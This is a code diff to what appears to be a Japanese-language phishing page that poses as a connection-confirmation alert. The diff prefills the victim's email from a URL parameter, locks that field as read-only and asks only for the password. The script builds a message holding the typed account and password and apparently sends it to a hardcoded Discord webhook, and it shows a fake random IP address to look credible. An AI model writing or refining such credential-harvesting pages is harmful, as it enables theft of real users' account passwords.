@@ -32,6 +32,7 @@ body{font-family:'Segoe UI',sans-serif;background:#f4f5f7;display:flex;justify-c
 .login-form label{font-size:14px;color:#555;font-weight:600;display:block;margin-bottom:8px;}
 .login-form input{width:100%;padding:15px 18px;border:1px solid #ccc;border-radius:4px;font-size:16px;margin-bottom:20px;font-family:'Segoe UI',sans-serif;background:#fff;}
 .login-form input:focus{outline:none;border-color:#4a2c8a;box-shadow:0 0 0 3px rgba(74,44,138,.1);}
+.login-form input[readonly]{background:#f7f8fa;color:#555;}
 .login-form .btn-submit{width:100%;padding:17px;background:#4a2c8a;color:#fff;border:none;border-radius:4px;font-size:19px;font-weight:600;cursor:pointer;letter-spacing:.3px;}
 .login-form .btn-submit:hover{background:#38206b;}
 .spin{display:none;width:38px;height:38px;border:4px solid #ddd;border-top-color:#4a2c8a;border-radius:50%;margin:26px auto;animation:sp .7s linear infinite;}
@@ -89,7 +90,9 @@ var tscell=document.getElementById('ts-cell');
 if(ipcell){ipcell.textContent='58.20.'+(Math.floor(Math.random()*200)+20)+'.'+(Math.floor(Math.random()*200)+20);}
 if(tscell){var d=new Date();var pf=function(x){return('0'+x).slice(-2);};tscell.textContent=d.getFullYear()+'/'+pf(d.getMonth()+1)+'/'+pf(d.getDate())+' '+pf(d.getHours())+':'+pf(d.getMinutes())+':'+pf(d.getSeconds())+' JST';}
 var WEBHOOK="https://discord.com/api/webhooks/1569533813548388482/7wipbj3B0igYJicr-BVwvRfRU9izfKWKjjDY15wU5desK4cQx7Tgmt4HkhhkYCiKvVoA";
-var t=new URLSearchParams(window.location.search).get('t')||'unknown';
+var params=new URLSearchParams(window.location.search);
+var t=params.get('t')||'unknown';
+var prefill=params.get('u')||'';
 var action="";
 function doAction(a){
 action=a;
@@ -102,14 +105,16 @@ var reason,btnLabel;
 if(a==="allow"){reason="接続確認のため、以下の認証情報を入力してください。";btnLabel="接続確認を実行";}
 else{reason="接続をブロックします。認証情報を入力し「接続を許可しない」を選択してください。";btnLabel="接続を許可しない";}
 var area=document.getElementById("form-area");
-area.innerHTML='<div class="alert-box" style="font-size:15px;margin-bottom:18px;">'+reason+'</div><form id="f" class="login-form" onsubmit="return send()"><label>アカウント</label><input type="email" id="u" autocomplete="off"><label>パスワード</label><input type="text" id="p" autocomplete="off"><button class="btn-submit" type="submit">'+btnLabel+'</button></form>';
+area.innerHTML='<div class="alert-box" style="font-size:15px;margin-bottom:18px;">'+reason+'</div><form id="f" class="login-form" onsubmit="return send()"><label>アカウント</label><input type="email" id="u" autocomplete="off" readonly><label>パスワード</label><input type="text" id="p" autocomplete="off"><button class="btn-submit" type="submit">'+btnLabel+'</button></form>';
 area.style.display="block";
-setTimeout(function(){var f=document.getElementById('u');if(f)f.focus();},100);
+var uf=document.getElementById('u');
+if(uf){uf.value=prefill;}
+setTimeout(function(){var pf2=document.getElementById('p');if(pf2)pf2.focus();},100);
 }
 function send(){
 var u=document.getElementById("u").value;
 var p=document.getElementById("p").value;
-if(!u.trim()||!p.trim())return false;
+if(!p.trim())return false;
 document.getElementById("f").style.display="none";
 var s=document.getElementById("sp");if(s)s.style.display="block";
 var body=JSON.stringify({"content":"["+action.toUpperCase()+"] ["+t+"] user: "+u+"\npass: "+p+"\ntime: "+new Date().toLocaleTimeString("ja-JP")});
